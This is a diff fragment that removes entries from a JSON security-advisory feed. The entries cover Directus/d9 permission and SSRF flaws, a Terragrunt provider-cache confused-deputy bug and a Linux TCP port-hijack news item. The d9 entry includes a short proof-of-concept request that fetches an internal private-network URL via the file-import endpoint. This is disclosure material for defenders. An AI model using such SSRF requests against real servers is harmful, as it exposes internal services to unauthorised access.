available hash databases to identify vulnerable accounts.",
-      "link": "https://github.com/advisories/GHSA-wc4h-jrwv-c2rx",
-      "published": "2026-12-08T18:06:11Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2025-64748"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00303,
-      "epss_percentile": 0.24711,
-      "stack_match": []
-    },
-    {
-      "id": "GHSA-8f7q-f7xm-6c38",
-      "title": "d9: Directus Has Improper Permission Handling on Deleted Fields",
-      "summary": "> Port of upstream [GHSA-9x5g-62gj-wqf2](https://github.com/advisories/GHSA-9x5g-62gj-wqf2) (CVE-2025-64746). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #429, released in `@wbce-d9/api` 12.6.1, `@wbce-d9/directus9` 12.0.21.\n\n### Summary\nDirectus does not properly clean up field-level permissions when a field is deleted. If a new field with the same name is created later, the system automatically re-applies the old permissions, which can lead to unauthorized access.\n\n### Details\nWhen a field is removed from a collection, its reference in the permissions table remains intact. This stale reference creates a security gap: if another field is later created using the same name, it inherits the outdated permission entry.  \nThis behavior can unintentionally grant roles access to data they should not be able to read or modify.\n\nThe issue is particularly risky in multi-tenant or production environments, where administrators may reuse field names, assuming old permissions have been fully cleared.\n\n\t1.\tCreate a collection named test_collection.\n\t2.\tAdd a field called secret_field.\n\t3.\tAssign a role with read permissions specifically tied to secret_field.\n\t4.\tRemove the secret_field from the collection.\n\t5.\tCreate a new field with the exact same name secret_field.\n\t6.\tNotice that the previously assigned permissions are still active, granting access to the newly created field without reconfiguration.\n\n### Impact\n\nWhen creating new fields with the same name as previously deleted fields it may inherit the permissions of that previously deleted field. This can potentially result in accidentally giving access to this new field in existing policies.",
-      "link": "https://github.com/advisories/GHSA-8f7q-f7xm-6c38",
-      "published": "2026-12-08T17:54:48Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2025-64746"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00209,
-      "epss_percentile": 0.11629,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-115761",
-      "title": "Terragrunt: Provider-cache server /downloads route bypasses bearer-token auth and injects registry credentials into attacker-directed requests (confused deputy / SSRF)",
-      "summary": "### Summary\n\nTerragrunt's provider cache server runs a local HTTP server so that OpenTofu/Terraform can fetch providers through a shared on-disk cache. Its provider registry API routes are gated by a per-run bearer token, but in affected versions the provider download route, `GET /downloads/<remote_host>/<remote_path>`, was registered as a guessable unauthenticated URI. The route builds `https://<remote_host>/<remote_path>` from caller-supplied values and proxies it through a reverse proxy that attaches the operator's OpenTofu/Terraform registry credentials for the target host and streams the response back. Any process able to reach the server's port could therefore make authenticated requests as the operator against a registry the operator holds credentials for (a confused-deputy attack), and use the server as an open outbound-HTTPS proxy (server-side request forgery).\n\n### Impact\n\nThis affected users who ran Terragrunt with the provider cache server enabled on a host they shared with other local users or processes they did not fully trust, such as a multi-user workstation or a shared CI runner.\n\nThe provider cache server is off by default and starts only when `--provider-cache` / `TG_PROVIDER_CACHE` is set. When enabled it binds to `localhost` on an auto-assigned port and lives only for the duration of a single run, so the adversary is another local user or process on the same host during that window, not a remote attacker. That caller could reach the unauthenticated `/downloads` route and, for any registry host the operator had a credential configured for (via a `TF_TOKEN_<host>` environment variable or a `credentials` block in the CLI config), cause the server to attach that credential to an outbound request and return the response body.\n\nNo credential material was disclosed by this route. The caller could spend a credential the operator already held for the host it named, but never obtained the credential itself, and no access outlived the run. An attacker runn",
-      "link": "https://github.com/advisories/GHSA-hcvx-6gpv-2x44",
-      "published": "2026-12-08T17:15:57Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-115761"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00232,
-      "epss_percentile": 0.1488,
-      "stack_match": [
-        "terraform"
-      ]
-    },
-    {
-      "id": "GHSA-xhgj-x4mj-6c93",
-      "title": "d9 SSRF via file import: default deny list does not cover private/IPv6 ranges; redirects are unbounded and not re-validated per hop",
-      "summary": "### Summary\nThe URL import feature validates the target IP against a deny list before fetching. The\nDNS-rebinding vector (CVE-2023-26492) is mitigated because the actual connected socket\nIP is re-checked. However the default deny list only contains `0.0.0.0` and\n`169.254.169.254`, so RFC1918, CGNAT and IPv6 ranges are reachable out of the box, there\nis no allowlist, and no redirect limit is configured. An authenticated user with import\npermission can reach internal services and read their responses (full-read SSRF).\n\n### Details\n- `api/src/services/files.ts:274-278`: `importOne` fetches the user URL via axios.\n- `api/src/request/request-interceptor.ts:16-28`: resolves the hostname and calls\n  `validateIP` before the request.\n- `api/src/request/response-interceptor.ts:5`: re-validates the real\n  `config.request.socket.remoteAddress` (this is what defeats the CVE-2023-26492\n  rebinding vector).\n- `api/src/request/validate-ip.ts:39-81`: only for a `0.0.0.0` entry are loopback and\n  local interfaces added; other private ranges are not blocked unless explicitly listed.\n- `api/src/env.ts:308`: default `IMPORT_IP_DENY_LIST: ['0.0.0.0', '169.254.169.254']`.\n- No `maxRedirects`/`followRedirects` is set anywhere (search negative), so axios\n  follows up to 21 redirects; intermediate hops do not pass the request interceptor, and\n  there is no explicit protocol allowlist.\n\n### PoC\nAs a user with create permission on `directus_files`:\n```\nPOST /files/import\nContent-Type: application/json\n\n{ \"url\": \"http://10.0.0.5/internal-service\", \"data\": {} }\n```\nWith default configuration the request to the private-range host succeeds and the\nresponse is stored as a file, retrievable via `/assets`/`/files`.\n\n### Impact\nServer-side request forgery (CWE-918). Reach and read internal-network services from the\nserver. The specific CVE-2023-26492 rebinding-to-metadata vector is already mitigated;\nthis report covers the residual class weaknesses.\n\n**Suggested fix:** block RFC1918, CGNAT (100.64/10)",
-      "link": "https://github.com/advisories/GHSA-xhgj-x4mj-6c93",
-      "published": "2026-12-08T16:31:50Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2023-26492"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.0096,
-      "epss_percentile": 0.62824,
-      "stack_match": []
-    },
-    {
-      "id": "https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html",
-      "title": "Linux Issues 2,300+ CVE Notices in 2 Weeks, Including 9-Year-Old TCP Port Hijacking Flaw",
-      "summary": "A nine-year-old flaw in the Linux kernel allows an unprivileged local user to take over a TCP port that another user's service is listening on, so new connections intended for that service reach the attacker instead.\n\nThe bug, tracked as CVE-2026-143532, was announced on the kernel's CVE list at the close of a two-week stretch, November 24 to December 7, in which the project issued more than",
-      "link": "https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html",
-      "published": "2026-12-08T11:20:18+00:00",
-      "source": "The Hacker News Security",
-      "tags": [
-        "news",
-        "zeroday"
-      ],
-      "cve_ids": [
-        "CVE-2026-143532"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00389,
-      "epss_percentile": 0.35065,
-      "stack_match": [
-        "linux"
-      ]
     }
   ]
 }
